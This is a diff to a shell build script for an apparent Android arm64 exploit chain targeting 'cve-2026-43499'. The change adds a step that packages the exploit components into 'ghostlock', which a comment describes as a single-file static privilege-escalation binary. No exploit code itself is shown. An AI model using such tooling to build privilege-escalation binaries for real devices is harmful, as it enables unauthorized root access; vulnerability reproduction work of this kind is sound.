@@ -55,13 +55,13 @@ for c in ../tools/fix_tls.py "$(dirname "$0")/../tools/fix_tls.py" tools/fix_tls
   [ -f "$c" ] && FIXTLS="$c" && break
 done
 
-echo "[1/4] exp64 (static, $T)"
+echo "[1/5] exp64 (static, $T)"
 "$CC" $COMMON -fno-pie -pthread \
   "src/targets/$T/exp64/main.c" "src/targets/$T/exp64/stack.c" \
   -static -Wl,--strip-all -o build/embed/cve_exp64_arm64 2> build/exp64.log \
   || { echo FAIL exp64; tail -30 build/exp64.log; exit 1; }
 
-echo "[2/4] fix_tls (PT_TLS align -> 64)"
+echo "[2/5] fix_tls (PT_TLS align -> 64)"
 if [ -n "$FIXTLS" ]; then
   echo "       using $FIXTLS"
   python "$FIXTLS" build/embed/cve_exp64_arm64 \
@@ -72,13 +72,13 @@ else
   exit 1
 fi
 
-echo "[3/4] hu (PIE)"
+echo "[3/5] hu (PIE)"
 "$CC" $COMMON -fPIE -pie "src/targets/$T/hu.c" \
   -Wl,--dynamic-linker=/system/bin/linker64 -Wl,--strip-debug \
   -o build/embed/hu_arm64 2> build/hu.log \
   || { echo FAIL hu; tail -30 build/hu.log; exit 1; }
 
-echo "[4/4] preload -> $OUT/cve-2026-43499"
+echo "[4/5] preload -> $OUT/cve-2026-43499"
 # 注意：exp64_blob.S 用 .incbin 把 build/embed/cve_exp64_arm64 整个塞进来，
 # 所以必须在 fix_tls 之后才链接 .so（否则内嵌的是未修正 TLS 的旧副本）。
 "$CC" $COMMON -fPIC \
@@ -93,12 +93,22 @@ echo "[4/4] preload -> $OUT/cve-2026-43499"
 cp -f build/embed/cve_exp64_arm64 "$OUT/cve-exp64"
 cp -f build/embed/hu_arm64 "$OUT/hu"
 
+# ---- [5/5] ghostlock：单文件入口（内嵌 .so + hu）----
+echo "[5/5] ghostlock (static, 单文件提权入口)"
+cp -f "$OUT/cve-2026-43499" build/embed/ghostlock_cve.so
+cp -f build/embed/hu_arm64  build/embed/ghostlock_hu
+"$CC" $COMMON -fno-pie -pthread \
+  src/ghostlock/ghostlock.c src/ghostlock/ghostlock_blob.S \
+  -static -Wl,--strip-all -o "$OUT/ghostlock" 2> build/ghostlock.log \
+  || { echo FAIL ghostlock; tail -30 build/ghostlock.log; exit 1; }
+
 # 同步到 repro/bin/，让 repro/*.sh 直接可用
 RB="$(cd .. && pwd)/repro/bin"
 mkdir -p "$RB"
 cp -f "$OUT/cve-2026-43499" "$RB/"
 cp -f "$OUT/cve-exp64"      "$RB/"
 cp -f "$OUT/hu"             "$RB/"
+cp -f "$OUT/ghostlock"      "$RB/"
 
 echo
 echo "============ BUILD OK ($T) ============"
